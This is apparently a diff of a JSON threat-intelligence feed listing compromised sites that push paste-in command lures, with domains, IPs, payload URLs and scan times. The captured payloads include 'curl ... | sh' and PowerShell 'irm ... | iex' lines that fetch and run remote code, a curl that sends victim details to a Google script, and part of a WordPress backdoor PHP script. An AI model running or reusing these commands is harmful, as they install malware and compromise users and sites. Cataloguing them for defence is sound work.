@@ -1,5 +1,29 @@
 [
   {
+    "UrlDomain": "themoon24.net",
+    "DeliveryUrl": [
+      "browse-gh-codes.beer",
+      "script.google.com",
+      "softify.lat"
+    ],
+    "PayloadUrl": [
+      "https://softify.lat/u/8ecec3ba",
+      "https://script.google.com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec",
+      "https://softify.lat/w/8ecec3ba"
+    ],
+    "IP": [
+      "172.67.168.160"
+    ],
+    "Related": [],
+    "Payload": "curl -sL -d \"id=031f8c4a-2643-4b7e-bcb9-875f4a868383&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fthemoon24[.]net%2F&os=Linux%20x86_64&lastVisitAt=2026-12-07T18%3A08%3A17.593Z&lastShellAt=2026-12-07T18%3A08%3A17.593Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
+    "ResolvedDownloadUrl": [
+      "https://script.google.com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec",
+      "https://softify.lat/u/8ecec3ba"
+    ],
+    "ReportId": "cmxdl3yjz01do0omlmco09q7s",
+    "ScannedAt": "2026-12-07T18:09:03.894000+00:00"
+  },
+  {
     "UrlDomain": "erzade.cyou",
     "DeliveryUrl": [
       "worktogetherr.com"
@@ -7850,120 +7874,5 @@
     ],
     "ReportId": "cmx26hcgn05dl0omltj3w1855",
     "ScannedAt": "2026-11-29T18:34:06.357000+00:00"
-  },
-  {
-    "UrlDomain": "plantasmedicinalespara.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "185.250.200.122"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
-    ],
-    "ReportId": "cmx26b5mu054f0omlx86mwqys",
-    "ScannedAt": "2026-11-29T18:29:17.559000+00:00"
-  },
-  {
-    "UrlDomain": "karammachine.com",
-    "DeliveryUrl": [
-      "likingdropout.site"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "66.116.233.229"
-    ],
-    "Related": [],
-    "Payload": "$tok='xLa0Ce31jFGphi8e1G9M6pwNrsT3ABoit89u861c42w';$id='16893f793e465d99';$interval=420; function _ea_inv($cfg){ $r=array('ts'=>time(),'wp'=>(function_exists('get_bloginfo')?get_bloginfo('version'):''),'php'=>PHP_VERSION); $chk=function($p,$m){$o=array('path'=>$p,'exists'=>false,'marker'=>false,'size'=>0);if(!$p||!is_string($p))return $o; if(@is_file($p)){$b=@file_get_contents($p);$o['exists']=true;$o['size']=strlen((string)$b);$o['marker']=($b&&strpos($b,$m)!==false);}return $o;}; $r['stub']=$chk($cfg['stub'],$cfg['ctrl']); $vis=array('plugin'=>null,'paths'=>array()); foreach($cfg['vis_paths'] as $_vp){$vis['paths'][]=$chk($_vp,$cfg['vis']);} $found=null;foreach($vis['paths'] as $_p){if(!empty($_p['marker'])){$found=$_p;break;}} if(!$found){$pd=WP_CONTENT_DIR.'/plugins';if(@is_dir($pd)){foreach(@glob($pd.'/*/*.php')?:array() as $_f){$b=@file_get_contents($_f);if($b&&strpos($b,'// ea_plug')!==false){$found=$chk($_f,'// ea_plug');break;}}} $vis['plugin']=$found?:array('path'=>'','exists'=>false,'marker'=>false); $r['visitor']=$vis; $mu=array('path'=>'','exists'=>false,'marker'=>false);$md=WP_CONTENT_DIR.'/mu-plugins'; if(@is_dir($md)){foreach(@glob($md.'/*.php')?:array() as $_f){$b=@file_get_contents($_f);if($b&&strpos($b,'// ea_mu')!==false){$mu=$chk($_f,'// ea_mu');break;}}} $r['mu_autologin']=$mu; $ft=0;$fw=0;$td=WP_CONTENT_DIR.'/themes';if(@is_dir($td)){foreach(@glob($td.'/*/functions.php')?:array() as $_f){$ft++;$b=@file_get_contents($_f);if($b&&strpos($b,'// _ea_al')!==false)$fw++;}} $r['functions_autologin']=array('themes_total'=>$ft,'themes_with_marker'=>$fw); $wpc=array('path'=>(defined('ABSPATH')?ABSPATH.'wp-config.php':''),'exists'=>false,'marker'=>false); if($wpc['path']&&@is_file($wpc['path'])){$b=@file_get_contents($wpc['path']);$wpc['exists']=true;$wpc['marker']=($b&&(",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmx2635m904ur0omln29qcrx4",
-    "ScannedAt": "2026-11-29T18:23:04.310000+00:00"
-  },
-  {
-    "UrlDomain": "www.albericdervault.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "89.46.107.23"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
-    ],
-    "ReportId": "cmx260oer04s60oml4edpqulx",
-    "ScannedAt": "2026-11-29T18:21:08.686000+00:00"
-  },
-  {
-    "UrlDomain": "xocdiaonline.cards",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "188.114.96.0"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/600933c30d8fc133",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=a3946e3ded820e3d2f02885bf63c8a3a176d58bb9403b402&amp;_v=29932924",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=a3946e3ded820e3d2f02885bf63c8a3a176d58bb9403b402&_v=29932924",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/600933c30d8fc133'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/600933c30d8fc133"
-    ],
-    "ReportId": "cmx25fhkk04710omlyv9mjtgd",
-    "ScannedAt": "2026-11-29T18:04:40.040000+00:00"
-  },
-  {
-    "UrlDomain": "chapadaweek.com.br",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "31.97.165.113"
-    ],
-    "Related": [
-      {
-        "Value": "https://visitveadeiros.com.br/o-que-fazer-no-chapada-week-26/",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://codes-veri.beer/e908ef8a2e398ad4",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=7461e8c0bb505b66188eb183e88b86881ea65d410314faf5",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/e908ef8a2e398ad4'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/e908ef8a2e398ad4"
-    ],
-    "ReportId": "cmx25ep9n04670omlt42m8qfv",
-    "ScannedAt": "2026-11-29T18:04:03.371000+00:00"
   }
 ]
